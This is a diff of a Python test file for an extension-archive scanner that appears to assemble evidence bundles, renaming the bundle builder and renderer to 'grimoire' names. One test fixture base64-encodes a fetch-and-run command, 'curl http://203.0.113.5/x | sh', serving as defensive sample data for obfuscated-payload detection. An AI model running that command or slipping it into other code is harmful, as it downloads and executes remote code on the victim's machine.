@@ -1,4 +1,4 @@
-"""Tests for the evidence bundle builder (tasks 12.1 to 12.4, 12.9, 12.10, 12.17 to 12.19, 12.21, 12.23, 12.26)."""
+"""Tests for the GulyabaniGrimoire builder (tasks 12.1 to 12.4, 12.9, 12.10, 12.17 to 12.19, 12.21, 12.23, 12.26)."""
 
 from __future__ import annotations
 
@@ -7,10 +7,10 @@ import json
 
 from gulyabani.archive_reader import MANIFEST_PATH
 from gulyabani.constants import HEADER_MAX_CHARS
-from gulyabani.court.evidence_bundle import (
+from gulyabani.court.gulyabani_grimoire import (
     Admission,
     Candidate,
-    build_bundle,
+    build_grimoire,
     build_diff_excerpts,
     build_manifest_excerpt,
     empty_evidence,
@@ -18,7 +18,7 @@ from gulyabani.court.evidence_bundle import (
     sensitive_candidate,
     signal_order_key,
 )
-from gulyabani.court.render import excerpt_cost, render_bundle
+from gulyabani.court.render import excerpt_cost, render_grimoire
 from gulyabani.court.windows import TRUNCATION_MARKER
 from gulyabani.models import Excerpt
 from gulyabani.sensitive_lines import SensitiveLine
@@ -30,7 +30,7 @@ LIMIT = 800
 
 def build(files, signals=(), prior=None, manifest=None, **options):  # type: ignore[no-untyped-def]
     settings = settings_with(**options) if options else SETTINGS
-    return build_bundle(archive_of(files, manifest), list(signals), settings, prior_archive=prior)
+    return build_grimoire(archive_of(files, manifest), list(signals), settings, prior_archive=prior)
 
 
 # --- 12.1 metadata excerpts -----------------------------------------------------------------------
@@ -242,7 +242,7 @@ def test_a_tiny_budget_gives_an_empty_excerpt_list() -> None:
     bundle = build({MAIN: numbered(20)}, [sig(line=5), sig("evil_twin", "medium", None, None, "t")], evidence_bundle_max_chars=1200)
     assert bundle.excerpts == []
     assert len(bundle.coverage.signals_dropped) == 2
-    assert bundle.total_chars == len(render_bundle(bundle)) <= 1200
+    assert bundle.total_chars == len(render_grimoire(bundle)) <= 1200
 
 
 def test_hard_proof_metadata_is_admitted_first() -> None:
@@ -262,23 +262,23 @@ def test_normal_build_has_header_coverage_and_a_consistent_total() -> None:
     bundle = build({MAIN: numbered(40)}, [sig(line=10)])
     assert bundle.header.startswith("Coverage: ") and len(bundle.header) <= HEADER_MAX_CHARS
     assert bundle.coverage is not None and bundle.coverage.stage1_only is False
-    assert bundle.total_chars == len(render_bundle(bundle))
+    assert bundle.total_chars == len(render_grimoire(bundle))
     assert bundle.total_chars <= SETTINGS.evidence_bundle_max_chars
 
 
 def test_empty_evidence_archive() -> None:
     archive = archive_of({"extension/README.md": "hello"}, {"name": "x"})
     assert empty_evidence(archive) is True
-    bundle = build_bundle(archive, [sig("evil_twin", "medium", None, None, "t")], SETTINGS)
+    bundle = build_grimoire(archive, [sig("evil_twin", "medium", None, None, "t")], SETTINGS)
     assert bundle.excerpts == []
     assert bundle.coverage is not None and bundle.coverage.stage1_only is True
-    assert bundle.total_chars == len(render_bundle(bundle))
+    assert bundle.total_chars == len(render_grimoire(bundle))
 
 
 def test_manifest_only_archive_with_activation_events_is_not_empty_evidence() -> None:
     archive = archive_of({}, {"name": "x", "activationEvents": ["*"]})
     assert empty_evidence(archive) is False
-    bundle = build_bundle(archive, [], SETTINGS)
+    bundle = build_grimoire(archive, [], SETTINGS)
     assert [e.kind for e in bundle.excerpts] == ["manifest"]
 
 
@@ -305,7 +305,7 @@ def test_repeating_the_build_gives_an_identical_bundle_and_rendering() -> None:
     files = {MAIN: numbered(60) + "\nfetch(u);\n", OTHER: "exec(x);\n"}
     signals = [sig(line=10), sig("evil_twin", "medium", None, None, "t")]
     first, second = build(files, signals), build(files, signals)
-    assert first == second and render_bundle(first) == render_bundle(second)
+    assert first == second and render_grimoire(first) == render_grimoire(second)
 
 
 BLOB = base64.b64encode(b"curl http://203.0.113.5/x | sh; echo done. " * 20).decode()
@@ -384,7 +384,7 @@ def test_no_prior_archive_gives_no_diff_excerpts() -> None:
 
 def test_diff_excerpts_follow_the_manifest_excerpt_in_the_bundle() -> None:
     prior, target = diff_pair(2)
-    bundle = build_bundle(target, [], SETTINGS, prior_archive=prior)
+    bundle = build_grimoire(target, [], SETTINGS, prior_archive=prior)
     kinds = [e.kind for e in bundle.excerpts]
     assert kinds[:3] == ["manifest", "diff", "diff"]
 
